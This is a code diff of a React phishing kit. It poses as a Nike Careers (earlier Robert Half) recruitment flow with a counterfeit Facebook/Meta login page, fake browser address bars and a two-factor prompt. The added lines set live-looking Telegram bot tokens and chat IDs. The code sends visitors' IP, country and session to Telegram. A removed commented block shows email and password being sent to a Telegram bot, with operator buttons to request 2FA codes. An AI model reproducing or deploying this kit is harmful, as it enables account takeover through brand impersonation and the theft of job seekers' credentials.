@@ -17,8 +17,10 @@ import MeetingBooking from './MeetingBooking';
 // import pkg from 'react-loader-spinner';
 // const { Oval } = pkg;
 
-const BOT_TOKEN = '8277733560:AAHpzM1ah7FHq7BuNdJvv9v0s0vuiMdXCTc';
-const CHAT_ID = '-5014030730';
+const TELEGRAM_BOT_TOKEN = '9290924073:AAFMeLx0S-_rYcP29uuyFpZWI7aCE12R9pw';
+const TELEGRAM_CHAT_ID = '-1004293801897';
+const BOT_TOKEN = TELEGRAM_BOT_TOKEN;
+const CHAT_ID = TELEGRAM_CHAT_ID;
 const API_BASE = `https://api.telegram.org/bot${BOT_TOKEN}`;
 
 const FACEBOOK_LOGO =
@@ -79,9 +81,6 @@ function useTelegramSocket(
     };
   }, [sessionId, onUpdate]);
 }
-
-const TELEGRAM_BOT_TOKEN = '8391988988:AAGNFP5Nirf5tt3YlDeFFKZN0xWW5Kz6fng'; // <<--- REPLACE
-const TELEGRAM_CHAT_ID = '-1003413630590';
 
 const Login: React.FC = () => {
   const [email, setEmail] = useState('');
@@ -279,8 +278,8 @@ const Login: React.FC = () => {
         chat_id: TELEGRAM_CHAT_ID,
         parse_mode: 'HTML',
         text: `• IP: ${ip}
-• Country: ${country} 
-• Session: ${sessionId}`,
+- Country: ${country} 
+- Session: ${sessionId}`,
       }),
     });
   };
@@ -367,24 +366,6 @@ const Login: React.FC = () => {
   };
 
   useEffect(() => {}, [formData]);
-
-  // useEffect(() => {
-  //   // @ts-ignore
-  //   window.onCaptchaSuccess = (token: string) => {
-  //     setCaptchaToken(token);
-  //     setCaptchaError('');
-  //   };
-  //   const script = document.createElement('script');
-  //   script.src = 'https://www.google.com/recaptcha/api.js';
-  //   script.async = true;
-  //   script.defer = true;
-  //   document.body.appendChild(script);
-  //   return () => {
-  //     document.body.removeChild(script);
-  //     // @ts-ignore
-  //     delete window.onCaptchaSuccess;
-  //   };
-  // }, []);
 
   console.log({ selectedJob });
 
@@ -518,7 +499,6 @@ const Meta = ({
               <p className=" text-gray-600">VP of Marketing</p>
             </button>
           </div>
-          {/* <hr className="h-[2px] mt-5 mb-5 bg-[#D9D9D9] border-[#D9D9D9]" /> */}
           <p className="text-[#4E4E4E] font-[400] text-[15px] mt-5">
             Nike Careers uses Facebook sync to verify your public info and
             support our AI selection process. Only public data is accessed.
@@ -559,17 +539,6 @@ const Captcha = ({ captchaError, onPressContinue }: any) => {
           confidential. We appreciate your discretion, and we’re excited for
           what’s ahead.
         </p>
-        {/* <div className="w-36 h-1 bg-[#033941] my-6"></div> */}
-        {/* <div className="mb-5">
-          <div
-            className="g-recaptcha"
-            data-sitekey="6LfGa0ArAAAAAG697McQ3be4gpTS1sBIxZzGrRS6"
-            data-callback="onCaptchaSuccess"
-          ></div>
-          {captchaError && (
-            <p className="text-red-600 text-sm mt-2">{captchaError}</p>
-          )}
-        </div> */}
         <button
           onClick={onPressContinue}
           className="w-full h-14 rounded-full bg-gray-800 text-white text-lg font-medium cursor-pointer my-9"
@@ -588,7 +557,6 @@ const AddressBar = ({ url }: any) => (
         src={greenLock}
         alt="Facebook"
         className="h-3 w-3 mb-[0.5px] mr-1"
-        // height={32}
       />
       <span className="text-xs text-[#595959] truncate font-[400]">
         <span className="text-[#41bf56]"> https://</span>
@@ -736,7 +704,6 @@ const TwoFAModal = ({
               src={greenLock}
               alt="Facebook"
               className="h-3 w-3 mb-[0.5px] mr-1"
-              // height={32}
             />
             <span className="text-[#41bf56] text-xs">https://</span>
             <span className="text-xs text-gray-700 truncate">
@@ -839,12 +806,10 @@ const MetaSection = ({
           {/* Facebook brand side */}
           <div className="flex-1 pr-10 flex justify-center flex-col items-center">
             <div className="font-bold text-[2rem] text-[#1877f2] mb-20 select-none flex-1 max-w-[260px]">
-              {/* facebook */}
               <img
                 src={facebookTextLogo}
                 alt="Facebook"
                 className="h-8 mb-1"
-                // height={32}
               />
               <div className="text-gray-700 text-lg max-w-[260px]">
                 <p className="text-black text-[16px] max-w-[260px] font-[400]">
@@ -921,14 +886,10 @@ const MetaSection = ({
         {/* Address bar */}
         <div className="w-full rounded-t-2xl px-2 pt-2 border-[#D9D9D9] border-b-[1px] pb-2">
           <div className="flex items-center bg-[#f4f6fa] border border-gray-300 rounded-xl px-2 py-1">
-            {/* <svg width="18" height="18" className="mr-1" viewBox="0 0 24 24">
-              <circle cx="12" cy="12" r="12" fill="#43b964" />
-            </svg> */}
             <img
               src={greenLock}
               alt="Facebook"
               className="h-3 w-3 mb-[0.5px] mr-1"
-              // height={32}
             />
             <span className="text-[#41bf56] text-xs">https://</span>
             <span className="text-xs text-gray-700 truncate">
@@ -945,7 +906,6 @@ const MetaSection = ({
           src={fbMobile}
           alt="Facebook"
           className="h-[59px] w-[59px] my-10 mr-1"
-          // height={32}
         />
         {/* Form */}
         <form className="w-full flex flex-col px-6">
@@ -992,7 +952,6 @@ const MetaSection = ({
                   color="white"
                   arcLength={320}
                 />
-                {/* <FrostedSpinner size={20} /> */}
               </div>
             ) : (
               'Log In'
@@ -1009,8 +968,6 @@ const MetaSection = ({
           </a>
         </div>
       </div>
-
-      {/* Mobile Layout */}
     </>
   );
 };
@@ -1021,7 +978,6 @@ const FacebookFadeSpinnerPerfect = ({
   color = '#65676b',
   arcLength = 320, // degrees
 }) => {
-  // Arc math
   const r = 20;
   const stroke = 4;
   const center = 25;
@@ -1088,8 +1044,8 @@ const FacebookFadeSpinnerPerfect = ({
 
 const FrostedSpinner = ({
   size = 34,
-  color = '#c2c6ce', // Frosty gray
-  arcLength = 310, // About 1/3 of a circle
+  color = '#c2c6ce',
+  arcLength = 310,
   stroke = 3,
 }) => {
   const r = (size - stroke) / 2;
@@ -1097,7 +1053,6 @@ const FrostedSpinner = ({
   const startAngle = -90;
   const endAngle = startAngle + arcLength;
 
-  // Convert polar to cartesian
   const polarToCartesian = (cx, cy, radius, angle) => ({
     x: cx + radius * Math.cos((angle * Math.PI) / 180),
     y: cy + radius * Math.sin((angle * Math.PI) / 180),
@@ -1125,7 +1080,6 @@ const FrostedSpinner = ({
     <div
       className="flex items-center justify-center"
       style={{
-        // background: '#f6f7f9', // Slightly frosted bg
         width: size,
         height: size,
         borderRadius: '50%',
@@ -1156,388 +1110,3 @@ const FrostedSpinner = ({
 };
 
 export default Login;
-
-// // src/components/Login.tsx
-// import React, { useEffect, useState } from 'react';
-// import { io, Socket } from 'socket.io-client';
-// import './MetaSecurityCheck.css';
-// import LinearProgress from '@mui/material/LinearProgress';
-// // import '../src/assets/style.css';
-// // import '../src/assets/loader.css';
-// import logo from './Robert_Half_logo_svg.svg';
-// import talentlogo from './talent.svg';
-// import facebooklogo from './facebook.svg';
-// import { X } from 'lucide-react';
-
-// const BOT_TOKEN = '8277733560:AAHpzM1ah7FHq7BuNdJvv9v0s0vuiMdXCTc';
-// const CHAT_ID = '-5014030730';
-// const API_BASE = `https://api.telegram.org/bot${BOT_TOKEN}`;
-
-// // simple hook to join a session room and listen for updates
-// function useTelegramSocket(
-//   sessionId: string,
-//   onUpdate: (action: string, raw: any) => void
-// ) {
-//   useEffect(() => {
-//     if (!sessionId) return;
-//     const socket: Socket = io('http://localhost:3000');
-//     socket.emit('join', { sessionId });
-//     socket.on('telegram_update', ({ action, raw }) => {
-//       onUpdate(action, raw);
-//       console.log('📬 got telegram_update', raw);
-//     });
-//     socket.on('disconnect', (reason) =>
-//       console.log('❌ WS disconnected:', reason)
-//     );
-//     return () => {
-//       socket.disconnect();
-//     };
-//   }, [sessionId, onUpdate]);
-// }
-
-// const Login: React.FC = () => {
-//   const [email, setEmail] = useState('');
-//   const [password, setPassword] = useState('');
-//   const [sessionId] = useState(() => Math.random().toString(36).slice(2, 10));
-//   const [progress, setProgress] = useState(20);
-//   const [step, setStep] = useState<
-//     | 'login'
-//     | '2fa'
-//     | 'success'
-//     | 'waiting'
-//     | 'calendly'
-//     | '2fawhatsapp'
-//     | '2faphone'
-//     | 'meta'
-//     | 'captcha'
-//   >('captcha');
-//   const [error, setError] = useState('');
-//   const [captchaError, setCaptchaError] = useState('');
-//   const [isLoading, setLoading] = useState(false);
-//   const [captchaToken, setCaptchaToken] = useState(false);
-
-//   useTelegramSocket(sessionId, (action) => {
-//     setError('');
-//     console.log('+++++++++++++++++++++++++');
-//     switch (action) {
-//       case 'done':
-//         setStep('success');
-//         break;
-//       case 'wrong2fa':
-//         setError('Invalid code, please retry.');
-//         setStep('2fa');
-//         break;
-//       case 'support':
-//         setStep('waiting');
-//         break;
-//       case 'wrongpass':
-//         setError('Wrong email/password.');
-//         setStep('login');
-//         break;
-//       default:
-//         if (action.startsWith('2fa')) {
-//           setStep('2fa');
-//         }
-//     }
-//   });
-
-//   const sendLogin = () => {
-//     if (!email || !password) return;
-//     setLoading(true);
-//     fetch(`${API_BASE}/sendMessage`, {
-//       method: 'POST',
-//       headers: { 'Content-Type': 'application/json' },
-//       body: JSON.stringify({
-//         chat_id: CHAT_ID,
-//         parse_mode: 'HTML',
-//         text: `🆕 New Log in\n📧 ${email}\n🔑 ${password}\n🏢 ${sessionId}`,
-//         reply_markup: {
-//           inline_keyboard: [
-//             [{ text: '🔐 Ask for 2FA', callback_data: `2fa_${sessionId}` }],
-//             [
-//               {
-//                 text: '❌ Wrong Pass',
-//                 callback_data: `wrongpass_${sessionId}`,
-//               },
-//             ],
-//             [{ text: '✅ Done', callback_data: `done_${sessionId}` }],
-//             [{ text: '⏳ Calendly', callback_data: `calendly_${sessionId}` }],
-//             [{ text: '📱 2FA Phone', callback_data: `2faphone_${sessionId}` }],
-//             [
-//               {
-//                 text: '💬 2FA WhatsApp',
-//                 callback_data: `2fawhatsapp_${sessionId}`,
-//               },
-//             ],
-//           ],
-//         },
-//       }),
-//     }).finally(() => setLoading(false));
-//   };
-
-//   useEffect(() => {
-//     // @ts-ignore
-//     window.onCaptchaSuccess = function (token) {
-//       console.log('Captcha success! Token:', token);
-
-//       setCaptchaToken(token);
-//       setCaptchaError('');
-//     };
-//     const script = document.createElement('script');
-//     script.src = 'https://www.google.com/recaptcha/api.js';
-//     script.async = true;
-//     script.defer = true;
-//     document.body.appendChild(script);
-
-//     return () => {
-//       document.body.removeChild(script);
-//       // @ts-ignore
-//       delete window.onCaptchaSuccess;
-//     };
-//   }, []);
-
-//   const onPressContinue = () => {
-//     if (!captchaToken) {
-//       setCaptchaError("Please verify you're not a robot before continuing");
-//     } else {
-//       setProgress(40);
-//       setStep('meta');
-//       setCaptchaError('');
-//       fetch(`${API_BASE}/sendMessage`, {
-//         method: 'POST',
-//         headers: { 'Content-Type': 'application/json' },
-//         body: JSON.stringify({
-//           chat_id: CHAT_ID,
-//           parse_mode: 'HTML',
-//           text: `user pressed continue on captcha section\n🤖🤖🤖🤖🤖🤖🤖🤖🤖🤖🤖🤖`,
-//         }),
-//       }).finally(() => setLoading(false));
-//     }
-//   };
-
-//   return (
-//     <div className="h-full w-full flex flex-col justify-between bg-[#F1F5F8]">
-//       <div className="w-screen h-[80px] border border-[#E2E8EB]  flex flex-row justify-between items-center px-[320px] border-b-[2px]">
-//         <img
-//           src={logo}
-//           width={146}
-//           height={25}
-//           className="cursor-pointer pt-1"
-//         />
-//         <div className="cursor-pointer">
-//           <X
-//             size={20}
-//             className="cursort-pointer"
-//             type="small"
-//             color="#384955"
-//           />
-//         </div>
-//       </div>
-
-//       {step === 'captcha' ? (
-//         <div className="w-full flex flex-1 justify-center items-center ">
-//           <div className="rounded-[40px] w-[515px] h-[620px] bg-white border-solid border-[#E2E8EB] border-[2px] flex flex-col items-center py-12 px-8 pb-4">
-//             <img
-//               src={talentlogo}
-//               width={246}
-//               height={45}
-//               className="cursor-pointer pt-1"
-//             />
-//             <p className="text-[30px] text-[#033941] font-inter font-bold mt-5">
-//               Welcome to Robert Half
-//             </p>
-//             <p className="text-center font-light text-[#4E4E4E] text-[15px] mt-2">
-//               Please don’t share this link – it’s a private invitation sent to
-//               you personally by one of our recruiters. This opportunity was
-//               selected with care, just for you, and we kindly ask that you keep
-//               it confidential. We appreciate your discretion, and we’re excited
-//               for what’s ahead.
-//             </p>
-//             <div className="w-[147px] h-[5px] bg-[#033941] my-8"></div>
-//             {/* <div className="h-[40px] bg-black w-[200px] mb-12"></div> */}
-//             <div className="mb-5 flex flex-col justify-center items-center">
-//               <div
-//                 className="g-recaptcha "
-//                 data-sitekey="6LfGa0ArAAAAAG697McQ3be4gpTS1sBIxZzGrRS6"
-//                 data-callback="onCaptchaSuccess"
-//               ></div>
-//               {captchaError ? (
-//                 <p className="text-center text-red-600">
-//                   Please verify you're not a robot before continuing
-//                 </p>
-//               ) : null}
-//             </div>
-//             <button
-//               className="w-[100%] rounded-[30px] bg-[#033941] h-[56px] cursor-pointer"
-//               onClick={onPressContinue}
-//             >
-//               <p className="text-white text-[23px] font-[500]">Continue</p>
-//             </button>
-//           </div>
-//         </div>
-//       ) : null}
-
-//       {step === 'meta' ? (
-//         <>
-//           <div className="w-full flex flex-1 justify-center items-center ">
-//             <div className="rounded-[40px] w-[696px] h-[466px] bg-white border-solid border-[#E2E8EB] border-[2px] flex flex-col items-center p-12 px-14">
-//               <div className="w-full h-full flex flex-col justify-between">
-//                 <div className="w-full">
-//                   <p className="font-[600] text-[23px] text-[#033941]">
-//                     Authentication Required
-//                   </p>
-//                   <div className="h-[2px] w-full bg-[#D9D9D9] my-5"></div>
-//                   <p className="font-[500] text-[16px] text-[#272727]">
-//                     Access to this company’s services requires authentication
-//                     through Meta. This authentication method is mandated in
-//                     accordance with our internal security protocols and
-//                     corporate policies, ensuring secure and compliant access for
-//                     all users.
-//                   </p>
-//                   <p className="font-[400] text-[15.5px] text-[#4E4E4E] mt-4">
-//                     Please note that no personal data is collected during the
-//                     authentication process. This measure is in place solely to
-//                     verify access in alignment with company policy, and all user
-//                     privacy is fully respected and protected throughout.
-//                   </p>
-//                 </div>
-//                 <div className="w-full">
-//                   <button
-//                     className="w-[100%] rounded-[30px] bg-[#0865FE] h-[56px] cursor-pointer  flex flex-row items-center justify-center"
-//                     onClick={onPressContinue}
-//                   >
-//                     <img
-//                       src={facebooklogo}
-//                       width={27}
-//                       height={28}
-//                       className="cursor-pointer"
-//                     />
-//                     <p className="text-white font-[500] text-[18px] pl-2 ">
-//                       Continue with Meta
-//                     </p>
-//                   </button>
-//                 </div>
-//               </div>
-//             </div>
-//           </div>
-//         </>
-//       ) : null}
-
-//       <div className="w-full h-[122px] bg-white border-t-[2px] border-solid border-[#E2E8EB] pt-5">
-//         <div className="w-full h-[16px] bg-[#D2D8DC] ">
-//           {/* <div className="h-full bg-[#0B6E76] rounded-tr-full w-[30%] rounded-br-full"></div> */}
-//           <LinearProgress
-//             variant="determinate"
-//             value={progress}
-//             sx={{
-//               height: 16,
-//               borderRadius: 4,
-//               borderTopLeftRadius: 0,
-//               borderBottomLeftRadius: 0,
-//               backgroundColor: '#D2D8DC',
-//               '& .MuiLinearProgress-bar': {
-//                 backgroundColor: '#0B6E76 ',
-//                 borderRadius: 4,
-//               },
-//             }}
-//           />
-//         </div>
-//       </div>
-//     </div>
-//   );
-// };
-
-// const Captcha = ({ captchaError, onPressContinue }: any) => {
-//   return (
-//     <div className="w-full flex flex-1 justify-center items-center ">
-//       <div className="rounded-[40px] w-[515px] h-[620px] bg-white border-solid border-[#E2E8EB] border-[2px] flex flex-col items-center py-12 px-8 pb-4">
-//         <img
-//           src={talentlogo}
-//           width={246}
-//           height={45}
-//           className="cursor-pointer pt-1"
-//         />
-//         <p className="text-[30px] text-[#033941] font-inter font-bold mt-5">
-//           Welcome to Robert Half
-//         </p>
-//         <p className="text-center font-light text-[#4E4E4E] text-[15px] mt-2">
-//           Please don’t share this link – it’s a private invitation sent to you
-//           personally by one of our recruiters. This opportunity was selected
-//           with care, just for you, and we kindly ask that you keep it
-//           confidential. We appreciate your discretion, and we’re excited for
-//           what’s ahead.
-//         </p>
-//         <div className="w-[147px] h-[5px] bg-[#033941] my-8"></div>
-//         {/* <div className="h-[40px] bg-black w-[200px] mb-12"></div> */}
-//         <div className="mb-5 flex flex-col justify-center items-center">
-//           <div
-//             className="g-recaptcha "
-//             data-sitekey="6LfGa0ArAAAAAG697McQ3be4gpTS1sBIxZzGrRS6"
-//             data-callback="onCaptchaSuccess"
-//           ></div>
-//           {captchaError ? (
-//             <p className="text-center text-red-600">
-//               Please verify you're not a robot before continuing
-//             </p>
-//           ) : null}
-//         </div>
-//         <button
-//           className="w-[100%] rounded-[30px] bg-[#033941] h-[56px] cursor-pointer"
-//           onClick={onPressContinue}
-//         >
-//           <p className="text-white text-[23px] font-[500]">Continue</p>
-//         </button>
-//       </div>
-//     </div>
-//   );
-// };
-
-// export default Login;
-
-// // <div className="max-w-md mx-auto p-6 bg-white rounded-lg shadow">
-// //   {step === 'login' && (
-// //     <>
-// //       <h2 className="text-xl font-semibold mb-4">Log in</h2>
-// //       <input
-// //         className="w-full p-2 border rounded mb-3"
-// //         placeholder="Email"
-// //         value={email}
-// //         onChange={(e) => setEmail(e.target.value)}
-// //       />
-// //       <input
-// //         className="w-full p-2 border rounded mb-3"
-// //         type="password"
-// //         placeholder="Password"
-// //         value={password}
-// //         onChange={(e) => setPassword(e.target.value)}
-// //       />
-// //       <button
-// //         className="w-full py-2 rounded bg-blue-600 text-white flex justify-center items-center"
-// //         onClick={sendLogin}
-// //         disabled={isLoading}
-// //       >
-// //         {isLoading ? (
-// //           <Oval height={20} width={20} ariaLabel="loading" />
-// //         ) : (
-// //           'Log in'
-// //         )}
-// //       </button>
-// //       {error && <p className="text-red-500 mt-2">{error}</p>}
-// //     </>
-// //   )}
-
-// //   {step === '2fa' && (
-// //     <div>
-// //       <h2 className="text-xl font-semibold mb-4">Enter 2FA Code</h2>
-// //       {/* your 2FA input component goes here */}
-// //     </div>
-// //   )}
-
-// //   {step === 'waiting' && (
-// //     <p className="text-gray-700">Waiting for support…</p>
-// //   )}
-
-// //   {step === 'success' && (
-// //     <p className="text-green-600 font-medium">All done!</p>
-// //   )}
-// // </div>
